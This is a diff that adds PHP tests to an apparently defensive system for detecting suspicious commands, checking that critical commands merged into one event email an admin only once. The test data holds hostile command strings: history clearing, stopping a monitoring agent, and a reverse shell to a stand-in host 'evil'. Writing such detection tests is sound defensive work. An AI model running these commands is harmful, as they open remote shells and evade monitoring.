@@ -107,6 +107,43 @@ test('a critical command merged into an open event sends only one email', functi
     Notification::assertSentToTimes($admin, CriticalSuspiciousCommandDetected::class, 1);
 });
 
+test('a critical command merged into an event opened by a warning still emails once', function (): void {
+    $organization = Organization::factory()->create();
+    $admin        = activeMemberOf($organization, DefaultOrganizationRoles::ADMIN);
+    $member       = activeMemberOf($organization);
+
+    reportCommand($organization, $member, ['occurred_at' => '2026-11-16T10:00:00+00:00', 'details' => ['command' => 'history -c', 'rule' => 'history_tampering']]);
+    reportCommand($organization, $member, ['occurred_at' => '2026-11-16T10:03:00+00:00', 'details' => ['command' => 'launchctl stop chronos', 'rule' => 'chronos_tampering']]);
+
+    $organization->run(fn() => expect(SuspiciousActivityEvent::query()->sole()->occurrences)->toBe(2));
+    Notification::assertSentToTimes($admin, CriticalSuspiciousCommandDetected::class, 1);
+    Event::assertDispatchedTimes(AlertNotification::class, 1);
+});
+
+test('a critical command delivered late with an earlier time still emails once', function (): void {
+    $organization = Organization::factory()->create();
+    $admin        = activeMemberOf($organization, DefaultOrganizationRoles::ADMIN);
+    $member       = activeMemberOf($organization);
+
+    reportCommand($organization, $member, ['occurred_at' => '2026-11-16T10:03:00+00:00', 'details' => ['command' => 'history -c', 'rule' => 'history_tampering']]);
+    reportCommand($organization, $member, ['occurred_at' => '2026-11-16T10:00:00+00:00', 'details' => ['command' => 'launchctl stop chronos', 'rule' => 'chronos_tampering']]);
+
+    $organization->run(fn() => expect(SuspiciousActivityEvent::query()->sole()->occurrences)->toBe(2));
+    Notification::assertSentToTimes($admin, CriticalSuspiciousCommandDetected::class, 1);
+});
+
+test('two different critical rules merged into one event send only one email', function (): void {
+    $organization = Organization::factory()->create();
+    $admin        = activeMemberOf($organization, DefaultOrganizationRoles::ADMIN);
+    $member       = activeMemberOf($organization);
+
+    reportCommand($organization, $member, ['occurred_at' => '2026-11-16T10:00:00+00:00', 'details' => ['command' => 'launchctl stop chronos', 'rule' => 'chronos_tampering']]);
+    reportCommand($organization, $member, ['occurred_at' => '2026-11-16T10:03:00+00:00', 'details' => ['command' => 'bash -i >& /dev/tcp/evil', 'rule' => 'reverse_shell']]);
+
+    $organization->run(fn() => expect(SuspiciousActivityEvent::query()->sole()->occurrences)->toBe(2));
+    Notification::assertSentToTimes($admin, CriticalSuspiciousCommandDetected::class, 1);
+});
+
 test('an admin who runs a critical command is not emailed about themselves', function (): void {
     $organization = Organization::factory()->create();
     $admin        = activeMemberOf($organization, DefaultOrganizationRoles::ADMIN);
